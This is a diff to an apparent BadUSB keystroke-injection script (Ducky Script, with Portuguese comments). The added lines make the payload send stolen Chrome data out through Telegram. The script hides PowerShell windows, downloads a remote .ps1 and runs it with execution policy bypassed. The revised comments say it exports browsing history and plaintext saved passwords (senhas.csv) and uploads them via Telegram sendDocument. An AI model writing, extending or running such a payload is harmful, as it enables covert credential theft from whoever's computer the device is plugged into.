@@ -7,9 +7,15 @@ REM  do Windows no momento da digitacao:
 REM    - Bruce "Portuguese (Brazil)" + Windows pt-BR (ABNT2)
 REM    - ou Bruce "English (US)" + Windows English (US)
 REM
-REM  Telegram: nao usado. Este .ps1 nao envia nada para a rede;
-REM  ele grava os arquivos apenas localmente em
-REM  C:\Users\Public\export-chrome-<data-hora>\.
+REM  Telegram (opcional): o primeiro comando grava token e chat_id
+REM  em C:\Users\Public\tg.txt (se o arquivo ainda nao existir).
+REM  Substitua SEU_TOKEN_AQUI e SEU_CHAT_ID_AQUI apenas na copia do
+REM  cartao SD; nao commite o token no repositorio publico.
+REM  O .ps1 le e apaga o tg.txt no inicio (antes das etapas que
+REM  podem demorar/falhar) e envia historico.csv, senhas.csv e
+REM  resumo.txt via Telegram (sendDocument) no final. Sem config
+REM  valida, nao envia nada. senhas.csv vai em texto puro: use um
+REM  chat privado e apague as mensagens depois.
 REM
 REM  Fluxo: baixa o .ps1 de forma sincrona (iwr) para
 REM  C:\Users\Public\a.ps1; o if($?) so executa com -File se o
@@ -32,6 +38,11 @@ REM
 REM  Comando principal: 237 caracteres (limite do Win+R: ~259)
 REM ============================================================
 DELAY 1000
+GUI r
+DELAY 600
+STRING powershell -NoP -w hidden -c "if(-not(Test-Path C:\Users\Public\tg.txt)){Set-Content C:\Users\Public\tg.txt 'SEU_TOKEN_AQUI SEU_CHAT_ID_AQUI'}"
+ENTER
+DELAY 2000
 GUI r
 DELAY 600
 STRING powershell -NoP -w hidden -c "iwr -useb https://github.com/gui-bsx/bad-usb/raw/main/Chrome/exportar-chrome.ps1 -OutFile C:\Users\Public\a.ps1; if($?){saps powershell '-w h -NoP -ep Bypass -File C:\Users\Public\a.ps1 -PularExportChrome'}"
